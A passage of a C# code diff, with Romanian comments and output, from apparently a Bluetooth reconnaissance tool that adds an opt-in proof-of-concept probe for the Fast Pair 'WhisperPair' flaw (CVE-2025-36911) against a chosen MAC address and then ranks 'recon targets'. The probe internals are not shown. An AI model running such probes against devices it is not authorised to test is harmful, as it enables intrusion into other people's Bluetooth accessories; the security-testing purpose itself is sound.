                     Console.WriteLine($"[RECON] Candidati actualizati salvati in: {targetsPath}");
+                }
+            }
+        }
+
+        // 5. PoC WhisperPair (--whisper-poc) - opt-in, o singură țintă explicită
+        if (opts.WhisperPoc)
+        {
+            Console.WriteLine("\n[WHISPER-POC] Test Key-based Pairing (CVE-2025-36911).");
+            Console.WriteLine("[WHISPER-POC] DOAR pe dispozitive proprii. Nu se face pairing BR/EDR, nu se scrie Account Key.");
+
+            if (string.IsNullOrWhiteSpace(opts.ConnectFilter))
+            {
+                Console.WriteLine("[WHISPER-POC] Fără țintă: folosește --whisper-poc=<MAC sau fragment MAC>. "
+                                + "Ex: --no-scan --whisper-poc=C4022CE2AD64");
+            }
+            else
+            {
+                var pocTargets = filteredDevices
+                    .Where(d => opts.MatchesFilter(d.MacAddress, d.Name))
+                    .ToList();
+
+                if (pocTargets.Count == 0)
+                {
+                    Console.WriteLine($"[WHISPER-POC] Nicio înregistrare pentru '{opts.ConnectFilter}'. "
+                                    + "Rulează --scan=10 sau folosește --no-scan cu un MAC din istoric.");
+                }
+                else
+                {
+                    int confirmed = 0;
+                    foreach (var target in pocTargets)
+                    {
+                        Console.WriteLine($"\n[WHISPER-POC] Țintă: {target.MacAddress} ({target.Name})");
+                        Console.WriteLine($"  Connectable(advertising): {target.Advertisement?.Connectable?.ToString() ?? "necunoscut"} "
+                                        + "- se încearcă oricum, conform paperului.");
+
+                        WhisperPairResult result = await KeyBasedPairingProber.ExecuteAsync(
+                            target, timeoutSeconds: 15, maxRetries: 3, responseTimeoutSeconds: 5);
+
+                        target.LastScanMode = "Active(WhisperPoc)";
+                        if (result.ProviderReplied)
+                        {
+                            confirmed++;
+                            target.Security ??= new PassiveSecurityInfo();
+                            target.Security.WhisperPairActiveConfirmed = true;
+                            target.Security.AuditNotes.Add(
+                                $"WHISPERPAIR confirmat activ: {result.Evidence}");
+                        }
+                    }
+
+                    await historyStore.SaveAsync();
+                    Console.WriteLine($"\n[WHISPER-POC] Finalizat: {confirmed}/{pocTargets.Count} răspunsuri pozitive.");
+
+                    if (confirmed > 0)
+                    {
+                        Console.WriteLine("\n[RECON] Triaj după PoC WhisperPair...");
+                        var reconEngine = ReconEngine.LoadFromFile(Path.Combine(baseDir, "vulnerabilities.json"));
+                        var updatedTargets = reconEngine.BuildTargets(filteredDevices);
+                        ReconEngine.PrintTriageSummary(updatedTargets);
+
+                        string targetsPath = Path.Combine(baseDir, "recon_targets.json");
+                        var candidates = updatedTargets.Where(t => t.Hypotheses.Count > 0).ToList();
+                        string targetsJson = JsonSerializer.Serialize(candidates, new JsonSerializerOptions { WriteIndented = true });
+                        await File.WriteAllTextAsync(targetsPath, targetsJson);
+                        Console.WriteLine($"[RECON] Candidati actualizati salvati in: {targetsPath}");
+                    }
                 }
             }
         }
